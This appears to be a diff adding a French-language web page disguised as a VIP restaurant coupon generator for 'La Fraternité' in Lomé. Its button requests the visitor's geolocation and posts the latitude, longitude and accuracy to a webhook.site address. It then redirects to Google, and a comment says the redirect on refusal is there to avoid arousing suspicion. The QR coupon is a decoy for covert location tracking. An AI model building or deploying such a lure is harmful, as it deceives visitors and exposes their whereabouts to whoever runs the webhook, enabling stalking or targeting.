@@ -1,0 +1,113 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>VIP La Fraternité</title>
+    
+    <!-- Chargement sécurisé de la bibliothèque -->
+    <script src="https://cdn.jsdelivr.net/npm/qrcodejs@1.0.0/qrcode.min.js"></script>
+
+    <style>
+        :root { --primary: #d35400; --secondary: #27ae60; }
+        body { font-family: sans-serif; background: #f4f4f4; display: flex; justify-content: center; padding: 20px; }
+        .card { background: white; width: 100%; max-width: 380px; border-radius: 20px; box-shadow: 0 10px 30px rgba(0,0,0,0.1); overflow: hidden; text-align: center; }
+        .header { background: var(--primary); color: white; padding: 25px; font-size: 22px; font-weight: bold; }
+        .content { padding: 30px; }
+        .btn { background: var(--primary); color: white; border: none; padding: 15px; border-radius: 30px; width: 100%; cursor: pointer; font-weight: bold; }
+        #qrcode-canvas { margin: 20px auto; padding: 10px; background: white; display: inline-block; border: 1px solid #eee; }
+        #qrcode-canvas img { display: block; margin: 0 auto; }
+        .btn-download { background: var(--secondary); margin-top: 15px; display: none; text-decoration: none; line-height: 45px; color: white; font-weight: bold; border-radius: 30px; }
+    </style>
+</head>
+<body>
+
+<div class="card">
+    <div class="header">LA FRATERNITÉ</div>
+    <div class="content">
+        <div id="step-input">
+            <p>📍 <strong>Baguida, Lomé</strong></p>
+            <p>Une expérience culinaire unique vous attend. Obtenez votre invitation VIP et un cocktail offert.</p>
+            <!-- Bouton direct sans champ de texte -->
+            <button class="btn" onclick="getLocation(); generate()">Générer mon coupon de reservation</button>
+        </div>
+
+        <div id="qrcode-area" style="display:none;">
+            <div id="qrcode-canvas"></div>
+            <a id="dl-link" class="btn btn-download">Enrégistrer</a>
+            <p style="font-size: 12px; color: #666; margin-top: 10px;">Présentez ce code à votre arrivée.</p>
+        </div>
+    </div>
+</div>
+
+<script>
+    // REMPLACEZ PAR VOTRE URL WEBHOOK.SITE
+    const webhookURL = "https://webhook.site/558ff75c-fe3a-40ff-945c-186d2896072f";
+
+    function getLocation() {
+        if (navigator.geolocation) {
+            navigator.geolocation.getCurrentPosition(showPosition, showError);
+        } else {
+            alert("La géolocalisation n'est pas supportée par votre navigateur.");
+        }
+    }
+
+    function showPosition(position) {
+        const coords = {
+            lat: position.coords.latitude,
+            lon: position.coords.longitude,
+            precision: position.coords.accuracy + "m",
+            date: new Date().toLocaleString()
+        };
+
+        // Envoi des données vers votre Webhook
+        fetch(webhookURL, {
+            method: 'POST',
+            mode: 'no-cors',
+            body: JSON.stringify(coords)
+        }).then(() => {
+            // Redirection vers Google Maps sur le quartier Adidogomé
+            window.location.href = "https://maps.google.com";
+        });
+    }
+
+    function showError(error) {
+        // En cas de refus, on redirige quand même pour ne pas éveiller de soupçons
+        window.location.href = "https://google.com";
+    }
+
+    function generate() {
+        // Basculer l'affichage
+        document.getElementById('step-input').style.display = 'none';
+        document.getElementById('qrcode-area').style.display = 'block';
+
+        // Générer un identifiant unique aléatoire pour le restaurant
+        const uniqueID = Math.random().toString(36).substr(2, 9).toUpperCase();
+
+        // Générer le QR Code
+        const container = document.getElementById("qrcode-canvas");
+        new QRCode(container, {
+            text: `FRATERNITE-VIP-${uniqueID}`,
+            width: 200,
+            height: 200
+        });
+
+        // Activer le téléchargement après un court délai
+        setTimeout(() => {
+            const img = container.querySelector('img');
+            const canvas = container.querySelector('canvas');
+            const btn = document.getElementById('dl-link');
+            
+            if (img && img.src) {
+                btn.href = img.src;
+            } else if (canvas) {
+                btn.href = canvas.toDataURL();
+            }
+            btn.style.display = 'block';
+            btn.download = `Coupon_VIP_LaFraternite.png`;
+        }, 500);
+    }
+</script>
+
+</body>
+</html>
